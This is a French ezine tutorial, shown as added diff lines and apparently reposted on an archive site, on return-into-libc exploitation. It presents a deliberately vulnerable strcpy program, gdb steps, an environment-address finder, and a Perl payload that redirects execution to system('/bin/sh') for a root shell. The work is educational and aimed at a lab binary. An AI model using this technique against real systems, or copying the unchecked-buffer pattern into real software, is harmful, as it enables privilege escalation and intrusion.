@@ -1,0 +1,290 @@
+mag_asm — Return into libcArticle 9
+
+Return into libc
+
+Article 9
+
+eZine lover (@eZine)
+Published in 
+mag asm
+ · 1 year ago
+
+CHAPEAU
+
+Nous allons voir comment utiliser une autre méthode plus souple pour permettre de prendre le contrôle d'un programme sans avoir recours à aucun shellcode.
+
+
+FIN CHAPEAU
+
+INTRODUCTION
+
+Il est en effet possible de retourner directement sur une fonction de la libc ou d'une autre bibliothèque de fonctions présentes dans l'espace mémoire du processus attaqué afin de l'exécuter.
+
+Cette méthode permet de contourner les patchs rendant la pile non exécutable ou encore d'exploiter des débordements impliquant de petits buffers (pas assez de place pour le shellcode).
+
+LE PROGRAMME
+
+ENCADRE : programme vulnérable
+
+#include <string.h> 
+int main( int argc, char **argv) 
+	{ 
+	char buffer[64]; 
+	strcpy(buffer,argv[1]); 
+	 return(0); 
+	}
+
+FIN ENCADRE
+
+
+ce programme (encadré ) comporte une faille classique impliquant la fonction strcpy().
+
+Aucune vérification n'est faite sur la taille de argv[1]. L'appel à strcpy() aura pour effet de copier la chaîne sur la pile tant qu'un caractère nul ne sera pas rencontré.
+
+
+Compilons le :
+
+gcc -g -wall vuln.c -o vuln
+
+puis lancons le debugger :
+
+gdb -q vuln
+
+ILLUSTRATION: ril1.jpg
+
+légende : désassemblons le programmer
+
+
+Plaçons un point d'arrêt sur strcpy()
+
+ILLUSTRATION: ril2.jpg
+
+légende : plaçons un breakpoint
+
+
+Nous pouvons maintenant lancer vuln avec comme premier argument cent caractères A.
+
+ILLUSTRATION: ril3.jpg
+
+légende : essayons une injection
+
+
+Notre buffer fait 64 octets, à la suite de ce buffer, on va donc trouver ebp (4 octets ) et aprés ebp, on trouvera eip.
+
+ILLUSTRATION: ril4.jpg
+
+légende : état de la pile
+
+
+Donc si nous entrons en argument une chaîne de caractère de plus de 68 octets (donc pour nous 76) en argv[1], l'appel de la fonction strcpy provoque un débordement de buffer en réécrivant notamment les sauvegardes des registres EBP/EIP.
+
+
+Rappel : EBP = pointeur de frame
+
+= pointeur d'instructions
+
+Exploitation
+
+il nous faut donc modifier la sauvegarde du registre EIP afin de faire retourner la fonction courante (main pour nous) sur une fonction de la libc.
+
+
+Nous allons donc essayer de récupérer l'adresse de la fonction system().
+
+ILLUSTRATION: ril5.jpg
+
+légende : trouver l'adresse de system()
+
+
+sous gdb, pour trouver une adresse d'une fonction telle que system() par exemple, on peut utiliser la commande : p system
+
+
+Il faudrait ensuite placer l'argument 1 de system() soit pour nous /bin/sh dans l'environnement
+
+Pour cela nous allons faire un export de /bin/sh.
+
+ILLUSTRATION : ril6.jpg
+
+légende : exporter /bin/bash
+
+
+Nous allons ensuite utiliser un programme écrit en C, assez simple pour trouver l'adresse en mémoire de la nouvelle variable d'environnement ( cf encadré : genv.c ).
+
+
+ENCADRE : genv.c
+
+#include <stdio.h> 
+
+int main(int argc, char *argv[]) 
+{ 
+
+        if (argc < 2) 
+        { 
+                printf("UTILISE UN ARGUMENT!!!"); 
+                exit(0); 
+        } 
+
+        char *addr; 
+        addr = getenv(argv[1]); 
+
+        if (addr != NULL) 
+                printf("%s est localisé en  b %p\n", argv[1], addr); 
+
+        return 0; 
+}
+
+FIN ENCADRE
+
+
+Nous pouvons donc maintenant avoir l'adresse de /bin/sh en mémoire
+
+ILLUSTRATION: ril7.jpg
+
+légende : trouver /bin/bash en mémoire
+
+
+Nous pouvons maintenant construire nos arguments:
+
+`perl -e 'print ''A'' x 76 . ''\x50\x88\xed\xb7'' . ''DCBA'' . ''\x89\xf3\xff\xbf'' ' `
+
+L'adresse de retour ici, DCBA engendrera une erreur mais on peut palier à cela en y mettant l'adresse en mémoire de la fonction exit() que l'on trouvera de la même manière que celle de system().
+
+
+Cette commande en perl, permet que lorsque dans ebp, le programme trouve l'adresse d'une fonction system(), il va aller chercher les arguments nécessaires après eip (adresse de /bin/sh).
+
+Quand cela est exécuté et terminé, il va essayer de retourner dans le programme principal et ce grâce au contenu de eip.
+
+Nous obtenons un shell root.
+
+Les outils pour nous aider
+
+rats
+
+il peut auditer des codes en python, perl, php, C et C++. ses outputs sont claires.
+
+ILLUSTRATION: ril8.jpg
+
+légende :lancement de rats
+
+ILLUSTRATION : ril9.jpg
+
+légende : visu de rats
+
+Chpax
+
+Chpax permet de voir les patch appliqués entre autre aux programmes et permet de modifier ceux-ci.
+
+ILLUSTRATION: ril10.jpg
+
+légende :voir les patch
+
+ILLUSTRATION : ril11.jpg
+
+légende : modifier les patch
+
+conclusion
+
+Nous voici à la conclusion de cet article ou nous avons vu un autre type de faille applicative.
+
+Il en existe d'autres, plus complexes mais ne brûlons pas les étapes, il faut une bonne compréhension des bases pour aborder des failles applicatives plus complexes.
+
+
+Franck Ebel | FaSm
+
+Share this article
+← previous
+New to Neperos ? Sign Up for free
+Let's discover also
+Local stack overflow and return-into-libc (from GSK project)
+the bug magazine
+@eZine • 4 years ago
+4 - Bypassing non-executable-stack during exploitation using return-to-libc
+open security
+@eZine • 3 years ago
+Dumping libc memory space to bypass ASLR
+tmp0ut
+@eZine • 1 year ago
+The return of the Rumpus
+the rumpus chronicles
+@eZine • 4 years ago
+Return to Oz
+computer games walkthroughs
+@paradox • 1 year ago
+1.11 Return To Original Entry Point Despite PIE
+tmp0ut
+@eZine • 4 years ago
+LM_&_1.PH2 Vmb.. the return...
+Legion Philes
+@eZine • 3 years ago
+9 - 1883: Democrats return to office
+capitalist democracy
+@eZine • 3 years ago
+Part Four: Tale of Darien - I Want to Return to that Negaverse
+Fan Fiction
+@LupinIII • 3 years ago
+Return of Catawba Wisdom
+Forgotten Ages Research
+@intro23 • 1 year ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 10 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 11 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
